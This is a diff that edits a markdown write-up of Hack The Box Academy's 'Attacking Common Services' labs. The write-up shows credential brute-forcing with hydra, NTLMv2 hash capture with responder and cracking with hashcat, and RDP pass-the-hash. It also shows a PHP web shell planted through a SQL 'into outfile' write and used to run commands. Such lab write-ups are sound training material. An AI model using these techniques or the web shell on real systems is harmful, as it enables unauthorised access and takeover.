@@ -72,7 +72,7 @@ unzip <downloaded zip>
 
 #### Technical Methodology & Exploit Execution:
 
-lets run nmap on the targat machine:
+let's run nmap on the target machine:
 ```bash
 nmap <target-IP>
 ```
@@ -80,16 +80,21 @@ nmap <target-IP>
 
 We can see on port 2121 the ftp proxy service.
 
-Question: What username is available for the FTP server?
-Answer: robin
-Method: lets initiate more thorough nmap scan on the found port 2121, using
+> **Lab Question**: What username is available for the FTP server?
+>
+> **Flag / Answer**: `robin`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+Let's initiate more thorough nmap scan on the found port 2121, using
 the command:
 ```bash
 nmap -sC -sV -p 2121 <target-IP>
 ```
 
 ![Figure 2.1 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/attacking-common-services/p002_01.jpg)
-*_Figure 2.1 — Lab execution and output verification (Page 2)_*
+*Figure 2.1 — Lab execution and output verification (Page 2)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -98,10 +103,10 @@ get users.list
 get passwords.list
 
 ![Figure 3.1 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/attacking-common-services/p003_01.jpg)
-*_Figure 3.1 — Lab execution and output verification (Page 3)_*
+*Figure 3.1 — Lab execution and output verification (Page 3)*
 
 ![Figure 3.2 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/attacking-common-services/p003_02.jpg)
-*_Figure 3.2 — Lab execution and output verification (Page 3)_*
+*Figure 3.2 — Lab execution and output verification (Page 3)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -115,10 +120,10 @@ hydra -L users.list -P passwords.list ftp://<target-IP>:2121
 The bruteforce found the credentials 'robin:7iz4rnckjsduza7'
 
 ![Figure 4.1 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/attacking-common-services/p004_01.jpg)
-*_Figure 4.1 — Lab execution and output verification (Page 4)_*
+*Figure 4.1 — Lab execution and output verification (Page 4)*
 
 ![Figure 4.2 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/attacking-common-services/p004_02.jpg)
-*_Figure 4.2 — Lab execution and output verification (Page 4)_*
+*Figure 4.2 — Lab execution and output verification (Page 4)*
 
 
 > **Lab Question (Page 5)**: Use the discovered username with its password to login via SSH and obtain the flag.txt file. Submit the contents as your answer.
@@ -128,7 +133,7 @@ The bruteforce found the credentials 'robin:7iz4rnckjsduza7'
 
 #### Technical Methodology & Exploit Execution:
 
-lets use the credentials obtained in the previous question to ssh login
+let's use the credentials obtained in the previous question to ssh login
 to the target machine:
 ```bash
 ssh robin@<target-IP>
@@ -141,13 +146,13 @@ then enter the password:
 Then we will find the flag in the present working directory:
 
 ![Figure 5.1 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/attacking-common-services/p005_01.jpg)
-*_Figure 5.1 — Lab execution and output verification (Page 5)_*
+*Figure 5.1 — Lab execution and output verification (Page 5)*
 
 ![Figure 5.2 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/attacking-common-services/p005_02.png)
-*_Figure 5.2 — Lab execution and output verification (Page 5)_*
+*Figure 5.2 — Lab execution and output verification (Page 5)*
 
 ![Figure 5.3 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/attacking-common-services/p005_03.jpg)
-*_Figure 5.3 — Lab execution and output verification (Page 5)_*
+*Figure 5.3 — Lab execution and output verification (Page 5)*
 
 
 ### Attacking SMB
@@ -175,13 +180,13 @@ Method 2: We can also use smbmap
 `smbmap -H <target-IP>`
 
 ![Figure 6.1 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/attacking-common-services/p006_01.jpg)
-*_Figure 6.1 — Lab execution and output verification (Page 6)_*
+*Figure 6.1 — Lab execution and output verification (Page 6)*
 
 ![Figure 6.2 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/attacking-common-services/p006_02.jpg)
-*_Figure 6.2 — Lab execution and output verification (Page 6)_*
+*Figure 6.2 — Lab execution and output verification (Page 6)*
 
 ![Figure 6.3 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/attacking-common-services/p006_03.jpg)
-*_Figure 6.3 — Lab execution and output verification (Page 6)_*
+*Figure 6.3 — Lab execution and output verification (Page 6)*
 
 
 ### Metasploit
@@ -212,10 +217,13 @@ set VERBOSE false
 set STOP_ON_SUCCESS true
 ```
 and when all is set:
+
+```bash
 run
+```
 
 ![Figure 7.1 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/attacking-common-services/p007_01.png)
-*_Figure 7.1 — Lab execution and output verification (Page 7)_*
+*Figure 7.1 — Lab execution and output verification (Page 7)*
 
 
 > **Lab Question (Page 8)**: Login as the user "jason" via SSH and find the flag.txt file. Submit the contents as your answer.
@@ -232,16 +240,15 @@ The ssh requires a private key.
 Now, during the previous question I first attempted to obtain the password via
 the SMB GGJ share, with anonymous login, and there was there 'id_rsa' but
 there was no download permissions.
-Lets try to access the share again, this time with 'jason' credentials – we can
+Let's try to access the share again, this time with 'jason' credentials – we can use 'smbclient' to download the file using 1 command:
 ```bash
-use 'smbclient' to download the file using 1 command:
 smbclient //10.129.130.196/GGJ -U jason -c 'get id_rsa
 id_rsa'
 ```
 and we enter the obtained password:
 
 
-Lets give the 'id_rsa' chmod 600 (only file's owner can read it), and then
+Let's give the 'id_rsa' chmod 600 (only file's owner can read it), and then
 reattempt to ssh login:
 ```bash
 chmod 600 id_rsa
@@ -249,20 +256,20 @@ ssh -i id_rsa jason@<target-IP>
 ```
 
 ![Figure 8.1 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/attacking-common-services/p008_01.jpg)
-*_Figure 8.1 — Lab execution and output verification (Page 8)_*
+*Figure 8.1 — Lab execution and output verification (Page 8)*
 
 ![Figure 8.2 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/attacking-common-services/p008_02.jpg)
-*_Figure 8.2 — Lab execution and output verification (Page 8)_*
+*Figure 8.2 — Lab execution and output verification (Page 8)*
 
 
 we are in.
-lets obtain the flag:
+let's obtain the flag:
 
 ![Figure 9.1 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/attacking-common-services/p009_01.jpg)
-*_Figure 9.1 — Lab execution and output verification (Page 9)_*
+*Figure 9.1 — Lab execution and output verification (Page 9)*
 
 ![Figure 9.2 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/attacking-common-services/p009_02.jpg)
-*_Figure 9.2 — Lab execution and output verification (Page 9)_*
+*Figure 9.2 — Lab execution and output verification (Page 9)*
 
 
 ### Attacking SQL Databases
@@ -281,41 +288,45 @@ nmap -sV <target-IP>
 
 
 It is a windows machine, running mssql on port 1433.
-Lets login to the mssql service with the provided credentials from the section
+Let's login to the mssql service with the provided credentials from the section
 'htbdbuser:MSSQLAccess01!':
+
+```bash
 mssqlclient.py -p 1433 htbdbuser@10.129.203.12
+```
+
 then enter the password:
 
 ![Figure 10.1 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/attacking-common-services/p010_01.jpg)
-*_Figure 10.1 — Lab execution and output verification (Page 10)_*
+*Figure 10.1 — Lab execution and output verification (Page 10)*
 
 ![Figure 10.2 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/attacking-common-services/p010_02.jpg)
-*_Figure 10.2 — Lab execution and output verification (Page 10)_*
+*Figure 10.2 — Lab execution and output verification (Page 10)*
 
 
-We are in. lets see what non-default databases we are dealing with here:
+We are in. let's see what non-default databases we are dealing with here:
 SELECT name FROM sys.databases WHERE name NOT IN ('master',
 'tempdb', 'model', 'msdb', 'resource');
 
 
-There are 2 databses – 'hmaildb' and 'flagDB', attempting to open either of
+There are 2 databases – 'hmaildb' and 'flagDB', attempting to open either of
 them will result with 'access denied':
 
 So in order to open them, we need to find 'mssqlsvc' credentials.
 Attempting to enable 'xp_cmdshell' won't work – our default user does not
 have the access to do so. So we will have to do something else.
 
-On the pwnbox – lets start 'responder' on the interface linked to the target
+On the pwnbox – let's start 'responder' on the interface linked to the target
 machine – 'tun0':
 ```bash
 sudo responder -I tun0
 ```
 
 ![Figure 11.1 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/attacking-common-services/p011_01.jpg)
-*_Figure 11.1 — Lab execution and output verification (Page 11)_*
+*Figure 11.1 — Lab execution and output verification (Page 11)*
 
 ![Figure 11.2 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/attacking-common-services/p011_02.jpg)
-*_Figure 11.2 — Lab execution and output verification (Page 11)_*
+*Figure 11.2 — Lab execution and output verification (Page 11)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -329,13 +340,13 @@ and while on the mssql CLI we wont get anything seems to be meaningful:
 On the responder – we will capture the NTLMv2 hash of 'mssqlsvc':
 
 ![Figure 12.1 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/attacking-common-services/p012_01.png)
-*_Figure 12.1 — Lab execution and output verification (Page 12)_*
+*Figure 12.1 — Lab execution and output verification (Page 12)*
 
 ![Figure 12.2 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/attacking-common-services/p012_02.jpg)
-*_Figure 12.2 — Lab execution and output verification (Page 12)_*
+*Figure 12.2 — Lab execution and output verification (Page 12)*
 
 ![Figure 12.3 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/attacking-common-services/p012_03.jpg)
-*_Figure 12.3 — Lab execution and output verification (Page 12)_*
+*Figure 12.3 — Lab execution and output verification (Page 12)*
 
 
 We obtained NTLMv2 hash, we will put that in a file called 'hash.txt':
@@ -344,7 +355,7 @@ echo 'mssqlsvc::WIN-02-4c....00' > hash.txt
 ```
 
 We need to crack it.
-Lets get to the pwnbox the rockyou.txt wordlist, and run the bruteforce on the
+Let's get to the pwnbox the rockyou.txt wordlist, and run the bruteforce on the
 hash using hashcat:
 ```bash
 hashcat -m 5600 hash.txt rockyou.txt
@@ -355,13 +366,13 @@ where -m 5600 is for NTLMv2 hash:
 *
 
 ![Figure 13.1 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/attacking-common-services/p013_01.jpg)
-*_Figure 13.1 — Lab execution and output verification (Page 13)_*
+*Figure 13.1 — Lab execution and output verification (Page 13)*
 
 ![Figure 13.2 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/attacking-common-services/p013_02.jpg)
-*_Figure 13.2 — Lab execution and output verification (Page 13)_*
+*Figure 13.2 — Lab execution and output verification (Page 13)*
 
 ![Figure 13.3 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/attacking-common-services/p013_03.jpg)
-*_Figure 13.3 — Lab execution and output verification (Page 13)_*
+*Figure 13.3 — Lab execution and output verification (Page 13)*
 
 
 > **Lab Question (Page 14)**: Enumerate the "flagDB" database and submit a flag as your answer.
@@ -371,12 +382,11 @@ where -m 5600 is for NTLMv2 hash:
 
 #### Technical Methodology & Exploit Execution:
 
-lets attempt to login to the MSSQL service to 'mssqlsvc' user in the
+let's attempt to login to the MSSQL service to 'mssqlsvc' user in the
 same way we did with 'htbdbuser':
 ```bash
-mssqlclient.py -p 1433 mssqlsvc@<target-IP>
+mssqlclient.py -p 1433 mssqlsvc@<target-IP> we enter the obtained 'princess1' password..
 ```
-we enter the obtained 'princess1' password..
 
 We get 'Encryption required', and failed login.
 
@@ -388,36 +398,36 @@ mssqlclient.py -p 1433 mssqlsvc@<target-IP> -windows-auth
 
 We are in.
 
-Lets use the 'flagDB' database we failed to access in the previous question:
+Let's use the 'flagDB' database we failed to access in the previous question:
 ```bash
 USE flagDB;
 ```
 
 ![Figure 14.1 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/attacking-common-services/p014_01.jpg)
-*_Figure 14.1 — Lab execution and output verification (Page 14)_*
+*Figure 14.1 — Lab execution and output verification (Page 14)*
 
 ![Figure 14.2 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/attacking-common-services/p014_02.jpg)
-*_Figure 14.2 — Lab execution and output verification (Page 14)_*
+*Figure 14.2 — Lab execution and output verification (Page 14)*
 
 
 Access granted.
-Lets see what tables we have on that database:
+Let's see what tables we have on that database:
 SELECT TABLE_NAME FROM INFORMATION_SCHEMA.TABLES WHERE
 TABLE_TYPE = 'BASE TABLE' AND TABLE_CATALOG = 'flagDB';
 
 
 The table is 'tb_flag'.
-Lets get the content of that table:
+Let's get the content of that table:
 select * from tb_flag;
 
 ![Figure 15.1 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/attacking-common-services/p015_01.jpg)
-*_Figure 15.1 — Lab execution and output verification (Page 15)_*
+*Figure 15.1 — Lab execution and output verification (Page 15)*
 
 ![Figure 15.2 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/attacking-common-services/p015_02.jpg)
-*_Figure 15.2 — Lab execution and output verification (Page 15)_*
+*Figure 15.2 — Lab execution and output verification (Page 15)*
 
 ![Figure 15.3 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/attacking-common-services/p015_03.jpg)
-*_Figure 15.3 — Lab execution and output verification (Page 15)_*
+*Figure 15.3 — Lab execution and output verification (Page 15)*
 
 
 ### Attacking RDP
@@ -429,7 +439,7 @@ select * from tb_flag;
 
 #### Technical Methodology & Exploit Execution:
 
-lets RDP login to the target machine with the provided credentials
+let's RDP login to the target machine with the provided credentials
 'htb-rdp:HTBRocks!' using the command:
 ```bash
 xfreerdp /v:<Target IP> /u:htb-rdp /p:HTBRocks! /dynamic-resolution
@@ -438,16 +448,20 @@ xfreerdp /v:<Target IP> /u:htb-rdp /p:HTBRocks! /dynamic-resolution
 
 We immidiaetly can observe the file on the desktop – 'pentest-notes.txt'
 
-Question: Which registry key needs to be changed to allow Pass-the-Hash with
-the RDP protocol?
-Answer: DisableRestrictedAdmin
-Method: 'restricted Admin Mode, which is disabled by default, should be enabled on the
+> **Lab Question**: Which registry key needs to be changed to allow Pass-the-Hash with the RDP protocol?
+>
+> **Flag / Answer**: `DisableRestrictedAdmin`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+'restricted Admin Mode, which is disabled by default, should be enabled on the
 target host; otherwise, we will be prompted with the following error:
 This can be enabled by adding a new registry key DisableRestrictedAdmin (REG_DWORD)
 under HKEY_LOCAL_MACHINE\System\CurrentControlSet\Control\Lsa.'
 
 ![Figure 16.1 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/attacking-common-services/p016_01.jpg)
-*_Figure 16.1 — Lab execution and output verification (Page 16)_*
+*Figure 16.1 — Lab execution and output verification (Page 16)*
 
 
 > **Lab Question (Page 17)**: Connect via RDP with the Administrator account and submit the flag.txt as you answer.
@@ -457,7 +471,7 @@ under HKEY_LOCAL_MACHINE\System\CurrentControlSet\Control\Lsa.'
 
 #### Technical Methodology & Exploit Execution:
 
-lets open the 'pentest-notes.txt' we found:
+let's open the 'pentest-notes.txt' we found:
 
 The full message in the file is this:
 'We found a hash from another machine Administrator account, we tried the
@@ -467,37 +481,34 @@ RDP Pass the Hash is not working.
 User: Administrator
 Hash: 0E14B9D6330BF16C30B1924111104824'
 
-Well then – lets enable RDP pass the hash, and RDP login with the
+Well then – let's enable RDP pass the hash, and RDP login with the
 administrator hash.
-To enable RDP we will change the 'DisableRestrictedAdmin' registry key, we will
+To enable RDP we will change the 'DisableRestrictedAdmin' registry key, we will use the cmd command:
 ```bash
-use the cmd command:
-reg add HKLM\System\CurrentControlSet\Control\Lsa /t
+reg add HKLM\System\CurrentControlSet\Control\Lsa /t REG_DWORD /v DisableRestrictedAdmin /d 0x0 /f
 ```
-REG_DWORD /v DisableRestrictedAdmin /d 0x0 /f
 
 
 Now we exit the 'htb-rdp' RDP session, and RDP login with the administrator
 hash, using the xfreerdp command:
 ```bash
-xfreerdp /v:<target-IP> /u:Administrator
-/pth:0E14B9D6330BF16C30B1924111104824 /dynamic-resolution
+xfreerdp /v:<target-IP> /u:Administrator /pth:0E14B9D6330BF16C30B1924111104824 /dynamic-resolution
 ```
 
 ![Figure 17.1 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/attacking-common-services/p017_01.jpg)
-*_Figure 17.1 — Lab execution and output verification (Page 17)_*
+*Figure 17.1 — Lab execution and output verification (Page 17)*
 
 ![Figure 17.2 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/attacking-common-services/p017_02.jpg)
-*_Figure 17.2 — Lab execution and output verification (Page 17)_*
+*Figure 17.2 — Lab execution and output verification (Page 17)*
 
 
 Here is the flag:
 
 ![Figure 18.1 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/attacking-common-services/p018_01.jpg)
-*_Figure 18.1 — Lab execution and output verification (Page 18)_*
+*Figure 18.1 — Lab execution and output verification (Page 18)*
 
 ![Figure 18.2 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/attacking-common-services/p018_02.jpg)
-*_Figure 18.2 — Lab execution and output verification (Page 18)_*
+*Figure 18.2 — Lab execution and output verification (Page 18)*
 
 
 ### Attacking DNS
@@ -511,9 +522,11 @@ Here is the flag:
 
 First, we will have to run subdomain brute-force enumeration.
 We will use the tool 'subbrute'
-Lets clone it and ready it for execution:
-git clone https://github.com/TheRook/subbrute.git >>
-/dev/null 2>&1
+Let's clone it and ready it for execution:
+
+```bash
+git clone https://github.com/TheRook/subbrute.git >> /dev/null 2>&1
+```
 
 ```bash
 cd subbrute
@@ -528,10 +541,10 @@ a single answer – 'ns.inlanefreight.htb'. that's our nameserver:
 ```
 
 ![Figure 19.1 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/attacking-common-services/p019_01.jpg)
-*_Figure 19.1 — Lab execution and output verification (Page 19)_*
+*Figure 19.1 — Lab execution and output verification (Page 19)*
 
 ![Figure 19.2 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/attacking-common-services/p019_02.jpg)
-*_Figure 19.2 — Lab execution and output verification (Page 19)_*
+*Figure 19.2 — Lab execution and output verification (Page 19)*
 
 
 Now, we need to link the nameserver to the target IP in '/etc/hosts':
@@ -543,24 +556,27 @@ and in it:
 
 
 Back to 'subbrute' folder:
-Lets put the nameserver in the 'resolvers.txt'.
+Let's put the nameserver in the 'resolvers.txt'.
 ```bash
 echo "ns.inlanefreight.htb" > resolvers.txt
 ```
 
+```bash
 ./subbrute.py inlanefreight.htb -s names.txt -r
+```
+
 resolvers.txt
 
 
 It found some results before it collapsed with an error, after some trial and
-error – Lets check the 'hr.inlanefreight.htb' subdomain, and run zone transfer
+error – Let's check the 'hr.inlanefreight.htb' subdomain, and run zone transfer
 on it:
 
 ![Figure 20.1 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/attacking-common-services/p020_01.jpg)
-*_Figure 20.1 — Lab execution and output verification (Page 20)_*
+*Figure 20.1 — Lab execution and output verification (Page 20)*
 
 ![Figure 20.2 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/attacking-common-services/p020_02.jpg)
-*_Figure 20.2 — Lab execution and output verification (Page 20)_*
+*Figure 20.2 — Lab execution and output verification (Page 20)*
 
 
 ```bash
@@ -568,7 +584,7 @@ dig axfr @<target-IP> hr.inlanefreight.htb
 ```
 
 ![Figure 21.1 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/attacking-common-services/p021_01.jpg)
-*_Figure 21.1 — Lab execution and output verification (Page 21)_*
+*Figure 21.1 — Lab execution and output verification (Page 21)*
 
 
 ### Attacking Email Services
@@ -580,15 +596,14 @@ dig axfr @<target-IP> hr.inlanefreight.htb
 
 #### Technical Methodology & Exploit Execution:
 
-we will get the 'users.list' from the resources bag to the pwnbox, and
+we will get the 'users.list' from the resources bag to the pwnbox, and run smtp bruteforce using the command:
 ```bash
-run smtp bruteforce using the command:
 smtp-user-enum -M RCPT -U users.list -D inlanefreight.htb -t
 `<target-IP>`
 ```
 
 ![Figure 22.1 — Lab execution and output verification (Page 22)](/assets/images/posts/htb-academy/attacking-common-services/p022_01.jpg)
-*_Figure 22.1 — Lab execution and output verification (Page 22)_*
+*Figure 22.1 — Lab execution and output verification (Page 22)*
 
 
 > **Lab Question (Page 23)**: Access the email account using the user credentials that you discovered and submit the flag in the email as your answer.
@@ -612,22 +627,22 @@ Now, time to login to the pop3 email service and get the flag:
 `telnet <target-IP> 110`
 
 
-Pop3 CLI is opened, lets login:
+Pop3 CLI is opened, let's login:
 USER marlin@inlanefreight.htb
 PASS poohbear
 
 ![Figure 23.1 — Lab execution and output verification (Page 23)](/assets/images/posts/htb-academy/attacking-common-services/p023_01.jpg)
-*_Figure 23.1 — Lab execution and output verification (Page 23)_*
+*Figure 23.1 — Lab execution and output verification (Page 23)*
 
 ![Figure 23.2 — Lab execution and output verification (Page 23)](/assets/images/posts/htb-academy/attacking-common-services/p023_02.jpg)
-*_Figure 23.2 — Lab execution and output verification (Page 23)_*
+*Figure 23.2 — Lab execution and output verification (Page 23)*
 
 
-Mailbox is locked and ready, we are in. lets list the mails:
+Mailbox is locked and ready, we are in. let's list the mails:
 LIST
 
 
-1 message, lets open it:
+1 message, let's open it:
 RETR 1
 
 
@@ -635,16 +650,16 @@ RETR 1
 *
 
 ![Figure 24.1 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/attacking-common-services/p024_01.jpg)
-*_Figure 24.1 — Lab execution and output verification (Page 24)_*
+*Figure 24.1 — Lab execution and output verification (Page 24)*
 
 ![Figure 24.2 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/attacking-common-services/p024_02.png)
-*_Figure 24.2 — Lab execution and output verification (Page 24)_*
+*Figure 24.2 — Lab execution and output verification (Page 24)*
 
 ![Figure 24.3 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/attacking-common-services/p024_03.png)
-*_Figure 24.3 — Lab execution and output verification (Page 24)_*
+*Figure 24.3 — Lab execution and output verification (Page 24)*
 
 ![Figure 24.4 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/attacking-common-services/p024_04.jpg)
-*_Figure 24.4 — Lab execution and output verification (Page 24)_*
+*Figure 24.4 — Lab execution and output verification (Page 24)*
 
 
 ### Capstone: Skills Assessment
@@ -661,21 +676,21 @@ addresses may change throughout the screenshots. *
 we will begin with nmap the target machine to see what services are running
 our there:
 
-The machine is running smtp, lets use that to run username emumaration. We
+The machine is running smtp, let's use that to run username emumaration. We
 will download from the resources bag the 'users.list' file, and run the following
 enumeration command:
 smtp-user-enum -M RCPT -U users.list -D inlanefreight.htb -t
 `<target-IP>`
 
 ![Figure 25.1 — Lab execution and output verification (Page 25)](/assets/images/posts/htb-academy/attacking-common-services/p025_01.jpg)
-*_Figure 25.1 — Lab execution and output verification (Page 25)_*
+*Figure 25.1 — Lab execution and output verification (Page 25)*
 
 ![Figure 25.2 — Lab execution and output verification (Page 25)](/assets/images/posts/htb-academy/attacking-common-services/p025_02.jpg)
-*_Figure 25.2 — Lab execution and output verification (Page 25)_*
+*Figure 25.2 — Lab execution and output verification (Page 25)*
 
 
 We found the username 'fiona',or more precisely – 'fiona@inlanefreight.htb' as
-valid username. Lets get her password, we will bruteforce the smtp service
+valid username. Let's get her password, we will bruteforce the smtp service
 with hydra, using rockyou.txt wordlist:
 ```bash
 hydra -l fiona@inlanefreight.htb -P rockyou.txt -f
@@ -684,7 +699,7 @@ hydra -l fiona@inlanefreight.htb -P rockyou.txt -f
 
 
 The credentials are: 'fiona:987654321'.
-Now that we know the credentials, lets open the https website, which we saw
+Now that we know the credentials, let's open the https website, which we saw
 running on the nmap scan:
 `https://<target-IP>`
 
@@ -692,15 +707,15 @@ running on the nmap scan:
 And we will be required to enter credentials:
 
 ![Figure 26.1 — Lab execution and output verification (Page 26)](/assets/images/posts/htb-academy/attacking-common-services/p026_01.jpg)
-*_Figure 26.1 — Lab execution and output verification (Page 26)_*
+*Figure 26.1 — Lab execution and output verification (Page 26)*
 
 ![Figure 26.2 — Lab execution and output verification (Page 26)](/assets/images/posts/htb-academy/attacking-common-services/p026_02.jpg)
-*_Figure 26.2 — Lab execution and output verification (Page 26)_*
+*Figure 26.2 — Lab execution and output verification (Page 26)*
 
 
 We will enter the obtained fiona credentials: 'fiona:987654321', and go in
 
-It seems to got to some file server, with 2 files available for download. Lets
+It seems to got to some file server, with 2 files available for download. Let's
 download them and open them in the pwnbox:
 
 What we can see, that there are 2 servers running on the machine, the first one
@@ -708,17 +723,17 @@ What we can see, that there are 2 servers running on the machine, the first one
 just accesses via the https, and can upload and download files, which are
 stored in the path of 'C:\CoreFTP'. And Apache service, running on http port 80
 (and 4443) – which its files are stored in 'C:\xampp\htdocs'.
-Lets take a look in the http website:
+Let's take a look in the http website:
 `http://<target-IP>`
 
 ![Figure 27.1 — Lab execution and output verification (Page 27)](/assets/images/posts/htb-academy/attacking-common-services/p027_01.png)
-*_Figure 27.1 — Lab execution and output verification (Page 27)_*
+*Figure 27.1 — Lab execution and output verification (Page 27)*
 
 ![Figure 27.2 — Lab execution and output verification (Page 27)](/assets/images/posts/htb-academy/attacking-common-services/p027_02.jpg)
-*_Figure 27.2 — Lab execution and output verification (Page 27)_*
+*Figure 27.2 — Lab execution and output verification (Page 27)*
 
 ![Figure 27.3 — Lab execution and output verification (Page 27)](/assets/images/posts/htb-academy/attacking-common-services/p027_03.jpg)
-*_Figure 27.3 — Lab execution and output verification (Page 27)_*
+*Figure 27.3 — Lab execution and output verification (Page 27)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -733,40 +748,40 @@ SELECT "<?php system($_GET['cmd']); ?>" into outfile
 Naming it 'backdoor.php'
 
 ![Figure 28.1 — Lab execution and output verification (Page 28)](/assets/images/posts/htb-academy/attacking-common-services/p028_01.png)
-*_Figure 28.1 — Lab execution and output verification (Page 28)_*
+*Figure 28.1 — Lab execution and output verification (Page 28)*
 
 ![Figure 28.2 — Lab execution and output verification (Page 28)](/assets/images/posts/htb-academy/attacking-common-services/p028_02.jpg)
-*_Figure 28.2 — Lab execution and output verification (Page 28)_*
+*Figure 28.2 — Lab execution and output verification (Page 28)*
 
 
 The file is uploaded.
-Lets have a small test of running 'whoami':
+Let's have a small test of running 'whoami':
 `http://<target-IP>/backdoor.php?cmd=whoami`
 
 
 We are system.
-Now lets run 'dir':
+Now let's run 'dir':
 `http://<target-IP>/backdoor.php?cmd=dir`
 
 
 We can see the 'backdoor.php'here along with other files. We are also can see
-the present working directoy (in the first output line).
+the present working directory (in the first output line).
 After some trial and error about flag can be found in the Admininistrator's
 Desktop:
 `http://<target-IP>/backdoor.php?cmd=dir`
 C:\Users\Administrator\Desktop
 
 ![Figure 29.1 — Lab execution and output verification (Page 29)](/assets/images/posts/htb-academy/attacking-common-services/p029_01.jpg)
-*_Figure 29.1 — Lab execution and output verification (Page 29)_*
+*Figure 29.1 — Lab execution and output verification (Page 29)*
 
 ![Figure 29.2 — Lab execution and output verification (Page 29)](/assets/images/posts/htb-academy/attacking-common-services/p029_02.jpg)
-*_Figure 29.2 — Lab execution and output verification (Page 29)_*
+*Figure 29.2 — Lab execution and output verification (Page 29)*
 
 ![Figure 29.3 — Lab execution and output verification (Page 29)](/assets/images/posts/htb-academy/attacking-common-services/p029_03.jpg)
-*_Figure 29.3 — Lab execution and output verification (Page 29)_*
+*Figure 29.3 — Lab execution and output verification (Page 29)*
 
 ![Figure 29.4 — Lab execution and output verification (Page 29)](/assets/images/posts/htb-academy/attacking-common-services/p029_04.jpg)
-*_Figure 29.4 — Lab execution and output verification (Page 29)_*
+*Figure 29.4 — Lab execution and output verification (Page 29)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -784,10 +799,10 @@ or
 select LOAD_FILE('C:/Users/Administrator/Desktop/flag.txt');
 
 ![Figure 30.1 — Lab execution and output verification (Page 30)](/assets/images/posts/htb-academy/attacking-common-services/p030_01.jpg)
-*_Figure 30.1 — Lab execution and output verification (Page 30)_*
+*Figure 30.1 — Lab execution and output verification (Page 30)*
 
 ![Figure 30.2 — Lab execution and output verification (Page 30)](/assets/images/posts/htb-academy/attacking-common-services/p030_02.jpg)
-*_Figure 30.2 — Lab execution and output verification (Page 30)_*
+*Figure 30.2 — Lab execution and output verification (Page 30)*
 
 
 ### Attacking Common Services - Medium
@@ -799,7 +814,7 @@ select LOAD_FILE('C:/Users/Administrator/Desktop/flag.txt');
 
 #### Technical Methodology & Exploit Execution:
 
-lets start with nmap scan to determine what services are running on
+let's start with nmap scan to determine what services are running on
 the server, we will make sure to scan ALL ports:
 ```bash
 nmap <target-IP> -p-
@@ -815,13 +830,13 @@ nmap <target-IP> -p 30021 -sV
 It seems we are dealing with ftp port.
 
 ![Figure 31.1 — Lab execution and output verification (Page 31)](/assets/images/posts/htb-academy/attacking-common-services/p031_01.jpg)
-*_Figure 31.1 — Lab execution and output verification (Page 31)_*
+*Figure 31.1 — Lab execution and output verification (Page 31)*
 
 ![Figure 31.2 — Lab execution and output verification (Page 31)](/assets/images/posts/htb-academy/attacking-common-services/p031_02.jpg)
-*_Figure 31.2 — Lab execution and output verification (Page 31)_*
+*Figure 31.2 — Lab execution and output verification (Page 31)*
 
 
-Lets conduct further scans on it:
+Let's conduct further scans on it:
 ```bash
 nmap <target-IP> -p 30021 -sV -sC
 ```
@@ -829,23 +844,23 @@ nmap <target-IP> -p 30021 -sV -sC
 
 anonymous FTP login is enabled.
 
-Lets see what's inside:
+Let's see what's inside:
 `ftp <target-IP> 30021`
 and 'ls' the server:
 
 There is a directory called 'simon'.
 
 ![Figure 32.1 — Lab execution and output verification (Page 32)](/assets/images/posts/htb-academy/attacking-common-services/p032_01.jpg)
-*_Figure 32.1 — Lab execution and output verification (Page 32)_*
+*Figure 32.1 — Lab execution and output verification (Page 32)*
 
 ![Figure 32.2 — Lab execution and output verification (Page 32)](/assets/images/posts/htb-academy/attacking-common-services/p032_02.jpg)
